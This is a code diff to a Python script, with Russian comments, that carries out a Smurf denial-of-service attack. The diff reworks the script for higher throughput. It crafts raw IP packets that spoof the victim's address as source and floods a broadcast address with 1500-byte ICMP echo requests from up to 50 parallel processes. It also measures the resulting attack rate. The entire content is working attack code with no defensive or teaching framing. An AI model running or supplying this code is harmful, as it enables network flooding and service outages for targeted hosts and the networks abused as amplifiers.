@@ -1,45 +1,32 @@
 import socket
 import struct
 import time
-
 import ipaddress
-from rich.console import Console
-from rich.progress import track
-from rich.panel import Panel
+import os
+from multiprocessing import Process, Value, Event
 
-from values import DEFAULT_SMURF_PACKET_COUNT, DEFAULT_SMURF_PACKET_INTERVAL, ICMP_ECHO_REQUEST
 from utils import calculate_checksum
+from values import ICMP_ECHO_REQUEST
 
-console = Console()
+# Настройки
+PAYLOAD_SIZE = 1500           # размер полезной нагрузки (байт)
+PACKET_COUNT = 10000          # всего пакетов
+CPU_CORES = os.cpu_count()    # количество ядер
+PROCESSES = min(50, CPU_CORES * 2)  # количество процессов
+BATCH_SIZE = 4                # количество пакетов в одном "батче" для sendto
 
+def build_icmp_echo(seq, payload_size=PAYLOAD_SIZE):
+    icmp_type = ICMP_ECHO_REQUEST
+    code = 0
+    checksum_icmp = 0
+    identifier = 1234
+    sequence = seq
+    payload = b'Q' * payload_size
 
-def get_default_mask(ip_str):
-    first_octet = int(ip_str.split('.')[0])
-    if 0 <= first_octet <= 127:
-        # Class A
-        return '255.0.0.0'
-    elif 128 <= first_octet <= 191:
-        # Class B
-        return '255.255.0.0'
-    elif 192 <= first_octet <= 223:
-        # Class C
-        return '255.255.255.0'
-    else:
-        # Для классов D и E или некорректных адресов
-        return None
-
-def calculate_broadcast(ip_str, mask_str):
-    ip = int(ipaddress.IPv4Address(ip_str))
-    mask = int(ipaddress.IPv4Address(mask_str))
-    broadcast = ip | (~mask & 0xFFFFFFFF)
-    return str(ipaddress.IPv4Address(broadcast))
-
-def get_broadcast_address(ip_str):
-    mask = get_default_mask(ip_str)
-    if not mask:
-        return None
-    broadcast = calculate_broadcast(ip_str, mask)
-    return broadcast
+    icmp_header = struct.pack('!BBHHH', icmp_type, code, checksum_icmp, identifier, sequence)
+    checksum_icmp = calculate_checksum(icmp_header + payload)
+    icmp_header = struct.pack('!BBHHH', icmp_type, code, checksum_icmp, identifier, sequence)
+    return icmp_header + payload
 
 def build_ip_header(source_ip, dest_ip, payload_len):
     version = 4
@@ -52,6 +39,7 @@ def build_ip_header(source_ip, dest_ip, payload_len):
     ttl = 64
     protocol = socket.IPPROTO_ICMP
     checksum_ip = 0
+
     src = socket.inet_aton(source_ip)
     dst = socket.inet_aton(dest_ip)
 
@@ -62,41 +50,68 @@ def build_ip_header(source_ip, dest_ip, payload_len):
     checksum_ip = calculate_checksum(ip_header)
     ip_header = struct.pack('!BBHHHBBH4s4s',
         ver_ihl, tos, total_length, identification, flags_offset,
-        ttl, protocol, socket.htons(checksum_ip), src, dst)
-
+        ttl, protocol, checksum_ip, src, dst)
     return ip_header
 
-def build_icmp_echo(seq):
-    icmp_type = ICMP_ECHO_REQUEST  
-    code = 0
-    checksum_icmp = 0
-    identifier = 1234
-    sequence = seq
-    payload = b'Q' * 56  
-
-    icmp_header = struct.pack('!BBHHH', icmp_type, code, checksum_icmp, identifier, sequence)
-    checksum_icmp = calculate_checksum(icmp_header + payload)
-    icmp_header = struct.pack('!BBHHH', icmp_type, code, socket.htons(checksum_icmp), identifier, sequence)
-
-    return icmp_header + payload
-
-def smurf_attack(target_ip, broadcast_ip, count=DEFAULT_SMURF_PACKET_COUNT, interval=DEFAULT_SMURF_PACKET_INTERVAL):
+def worker(target_ip, broadcast_ip, start_idx, end_idx, packet_block, total_bytes, start_event):
     try:
+        # RAW socket; мы указываем IP_HDRINCL, чтобы использовать наш IP-заголовок
         s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW)
+        # требуются права root/admin
+        s.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)   # <-- важно для spoofing
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_BROADCAST, 1)  # разрешаем отправку broadcast
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 50 * 1024 * 1024)  # 50 MB буфер
     except PermissionError:
-        console.print("[red]Ошибка:[/] нужно запустить с правами администратора/root.")
+        print("[ERROR] Нужно запускать с правами администратора/root")
         return
 
-    console.print(Panel(f"Запуск Smurf атаки на [cyan]{target_ip}[/cyan] через broadcast [magenta]{broadcast_ip}[/magenta]", border_style="blue"))
+    start_event.wait()  # ждём сигнал старта
 
-    for i in range(1, count + 1):
-        icmp_packet = build_icmp_echo(i)
-        ip_header = build_ip_header(target_ip, broadcast_ip, len(icmp_packet))
-        packet = ip_header + icmp_packet
+    local_total = 0
+    # Отправка пакетами блоками для ускорения
+    for i in range(start_idx, end_idx, BATCH_SIZE):
+        batch = packet_block[i:min(i+BATCH_SIZE, end_idx)]
+        for pkt in batch:
+            s.sendto(pkt, (broadcast_ip, 0))
+        local_total += sum(len(pkt) for pkt in batch)
 
-        s.sendto(packet, (broadcast_ip, 0))
-        console.print(f"[yellow]Пакет {i}[/yellow] отправлен: поддельный src=[cyan]{target_ip}[/cyan] -> dst=[magenta]{broadcast_ip}[/magenta]")
+    with total_bytes.get_lock():
+        total_bytes.value += local_total
 
-        time.sleep(interval)
+def smurf_attack(target_ip, broadcast_ip, packet_count=PACKET_COUNT):
+    print(f"[INFO] CPU cores: {CPU_CORES}, processes: {PROCESSES}, payload: {PAYLOAD_SIZE} bytes")
 
-    console.print(Panel("[green]Smurf атака завершена[/green]", border_style="green"))
+    # Предсоздание всех пакетов
+    packet_block = []
+    for i in range(packet_count):
+        icmp_pkt = build_icmp_echo(i)
+        ip_hdr = build_ip_header(target_ip, broadcast_ip, len(icmp_pkt))
+        packet_block.append(ip_hdr + icmp_pkt)
+
+    total_bytes = Value('i', 0)
+    start_event = Event()
+    procs = []
+
+    packets_per_proc = packet_count // PROCESSES
+    extra = packet_count % PROCESSES
+
+    start_idx = 0
+    for i in range(PROCESSES):
+        end_idx = start_idx + packets_per_proc + (1 if i < extra else 0)
+        p = Process(target=worker, args=(target_ip, broadcast_ip, start_idx, end_idx,
+                                         packet_block, total_bytes, start_event))
+        p.start()
+        procs.append(p)
+        start_idx = end_idx
+
+    # Замер времени и старт процессов
+    start_time = time.time()
+    start_event.set()
+
+    for p in procs:
+        p.join()
+
+    duration = time.time() - start_time
+    speed_mbps = (total_bytes.value * 8 / duration) / 1e6
+    print(f"[RESULT] Отправлено {total_bytes.value} байт за {duration:.3f} сек")
+    print(f"[RESULT] Скорость атаки: {speed_mbps:.2f} Мбит/с")
